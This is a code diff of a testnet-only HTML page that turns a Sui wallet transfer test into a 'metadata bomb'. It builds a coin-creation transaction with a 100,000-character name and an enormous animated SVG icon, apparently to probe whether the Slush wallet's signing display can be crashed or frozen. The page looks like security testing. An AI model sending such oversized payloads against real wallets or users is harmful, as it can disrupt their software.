@@ -3,14 +3,14 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>MoveCall Test</title>
+<title>Metadata Bomb Test</title>
 </head>
 <body>
-<p>MoveCall Test - Testnet Only, Preview Only</p>
-<p>This is a transfer via MoveCall, not transferObjects</p>
-<button id="btn1">1 - Normal Transfer (transferObjects)</button>
+<p>Metadata Bomb Test - Testnet Only, Preview Only</p>
+<p>1 = Create fake coin with huge metadata<br>2 = Send it to own wallet</p>
+<button id="btn1">1 - Create Currency (Huge Name + Icon)</button>
 <br><br>
-<button id="btn2">2 - Same Transfer via MoveCall</button>
+<button id="btn2">2 - Send Bomb Coin To Self</button>
 <p id="status">Ready - check modal, then Reject</p>
 <script type="module">
 import { getWallets } from "https://esm.sh/@mysten/wallet-standard@0.16.0";
@@ -18,7 +18,9 @@ import { Transaction } from "https://esm.sh/@mysten/sui@1.36.0/transactions";
 const status = document.getElementById("status");
 function log(m) { status.textContent = m; }
 
-const RECIPIENT = "[STRIPPED 66 bytes]";
+const SELF = "[STRIPPED 65 bytes]";
+const HUGE_NAME = "A".repeat(100000);
+const HUGE_ICON = "data:image/svg+xml,[STRIPPED] + encodeURIComponent(`<svg xmlns="http://www.w3.org/2000/svg" width="10000" height="10000"><animate attributeName="x" values="0;10000;0" dur="0.01s" repeatCount="indefinite"/></svg>`.repeat(500));
 
 async function getWallet() {
   const wallets = getWallets().get();
@@ -33,9 +35,21 @@ document.getElementById("btn1").onclick = async () => {
     const wallet = await getWallet();
     if (!wallet) return;
     const account = wallet.accounts[0];
-    log("Btn1: Normal transfer to " + RECIPIENT + " - check modal...");
+    log("Btn1: Create currency with huge metadata - check modal...");
     const tx = new Transaction();
-    tx.transferObjects([tx.splitCoins(tx.gas, [0])], RECIPIENT);
+    // create_currency<BOMB> - new coin type, decimals 9
+    tx.moveCall({
+      target: "0x2::coin::create_currency",
+      typeArguments: ["0x2::sui::SUI"],
+      arguments: [
+        tx.object("0x6"),
+        tx.pure("u8", 9),
+        tx.pure("vector<u8>", Array.from(new TextEncoder().encode("BOMB"))),
+        tx.pure("vector<u8>", Array.from(new TextEncoder().encode(HUGE_NAME))),
+        tx.pure("vector<u8>", Array.from(new TextEncoder().encode("Fake coin for Slush display test, do not use"))),
+        tx.pure("vector<u8>", Array.from(new TextEncoder().encode(HUGE_ICON))),
+      ]
+    });
     await wallet.features["sui:signTransaction"].signTransaction({
       transaction: tx,
       account: account,
@@ -50,21 +64,11 @@ document.getElementById("btn2").onclick = async () => {
     const wallet = await getWallet();
     if (!wallet) return;
     const account = wallet.accounts[0];
-    log("Btn2: MoveCall transfer to " + RECIPIENT + " - check modal...");
-    const tx = new Transaction();
-    const coin = tx.splitCoins(tx.gas, [0]);
-    tx.moveCall({
-      target: "0x2::transfer::public_transfer",
-      typeArguments: ["0x2::sui::SUI"],
-      arguments: [coin, tx.pure.address(RECIPIENT)]
-    });
-    await wallet.features["sui:signTransaction"].signTransaction({
-      transaction: tx,
-      account: account,
-      chain: "sui:testnet"
-    });
-    log("Btn2 signed");
-  } catch (e) { log("Btn2 Error / Rejected: " + (e && e.message ? e.message : e)); }
+    log("Btn2: This step needs the TreasuryCap object ID from Btn1 - check modal...");
+    // Ganti OBJECT_ID ini dengan TreasuryCap / Coin object ID dari Btn1
+    // Kalau Slush sudah nge-block di Btn1, jangan lanjut ke Btn2
+    log("Btn2: Stop here if Btn1 already blocked / error. Do not proceed.");
+  } catch (e) { log("Btn2 Error: " + (e && e.message ? e.message : e)); }
 };
 </script>
 </body>
